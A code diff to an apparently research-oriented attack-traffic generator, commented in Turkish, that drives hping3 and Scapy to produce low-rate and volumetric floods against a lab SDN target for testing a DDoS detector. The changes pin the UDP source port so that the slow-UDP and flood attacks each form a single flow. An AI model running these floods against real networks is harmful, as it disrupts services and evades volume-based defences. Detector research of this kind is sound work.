@@ -16,9 +16,9 @@ Her saldırı dilimi başlangıç/bitiş zamanını attack_log.csv'ye yazar
 Türler (PROJE_PLANI.md Adım 4):
   syn-pulse      kısa SYN patlaması + sessizlik (düşük ortalama hız) — Scapy
   table-flood    sabit kaynak, her pakette farklı hedef port — Scapy
-  slow-udp       hacim eşiğinin altında sürekli UDP — hping3
+  slow-udp       hacim eşiğinin altında sürekli UDP, tek akış — hping3
   low-icmp       düşük hızlı ICMP — hping3
-  volumetric-udp kontrol senaryosu: yüksek hızlı UDP — hping3
+  volumetric-udp kontrol senaryosu: yüksek hızlı UDP, tek akış — hping3
 
 Zamanlama darbe gerektiren türlerde (syn-pulse, table-flood) Scapy ile yapılır;
 diğerleri hping3'e bırakılır. Her tür parametriktir (hız, darbe süresi, aralık,
@@ -38,6 +38,10 @@ import attack_log  # noqa: E402
 DEFAULT_TARGET = "10.0.0.1"
 DEFAULT_HTTP_PORT = 80
 DEFAULT_UDP_PORT = 53
+# hping3 UDP saldırılarında sabit kaynak port. Verilmezse hping3 her pakette
+# kaynak portu artırır: her paket yeni bir 5'li akış ve PacketIn olur, kontrol
+# kanalı sınırı (karar 15) trafiği kenarda düşürür. Sabit port = tek akış.
+UDP_ATTACK_SPORT = 40000
 
 _stop = {"flag": False}
 
@@ -143,10 +147,12 @@ def _run_hping(args, target, attacker_ip, atype, params, duration, log):
 
 
 def attack_slow_udp(target, attacker_ip, log, dport, interval_us, duration):
-    """Hacim eşiğinin altında sürekli UDP (varsayılan ~20 paket/s)."""
-    _run_hping(["--udp", "-p", str(dport), "-i", "u%d" % interval_us, "-d", "64"],
+    """Hacim eşiğinin altında sürekli UDP (varsayılan ~20 paket/s), tek akış."""
+    _run_hping(["--udp", "-s", str(UDP_ATTACK_SPORT), "-k", "-p", str(dport),
+                "-i", "u%d" % interval_us, "-d", "64"],
                target, attacker_ip, attack_log.SLOW_UDP,
-               {"dport": dport, "interval_us": interval_us}, duration, log)
+               {"dport": dport, "interval_us": interval_us,
+                "sport": UDP_ATTACK_SPORT}, duration, log)
 
 
 def attack_low_icmp(target, attacker_ip, log, interval_us, duration):
@@ -157,10 +163,15 @@ def attack_low_icmp(target, attacker_ip, log, interval_us, duration):
 
 
 def attack_volumetric_udp(target, attacker_ip, log, dport, duration):
-    """Kontrol senaryosu: yüksek hızlı UDP (eşik dedektörü de yakalamalı)."""
-    _run_hping(["--udp", "-p", str(dport), "--flood", "-d", "512"],
+    """Kontrol senaryosu: yüksek hızlı UDP (eşik dedektörü de yakalamalı).
+
+    Tek akış: ilk paketten sonra kural yazılır, trafik hat hızında akar.
+    """
+    _run_hping(["--udp", "-s", str(UDP_ATTACK_SPORT), "-k", "-p", str(dport),
+                "--flood", "-d", "512"],
                target, attacker_ip, attack_log.VOLUMETRIC_UDP,
-               {"dport": dport, "mode": "flood"}, duration, log)
+               {"dport": dport, "mode": "flood", "sport": UDP_ATTACK_SPORT},
+               duration, log)
 
 
 # ------------------------------------------------------------------------ CLI
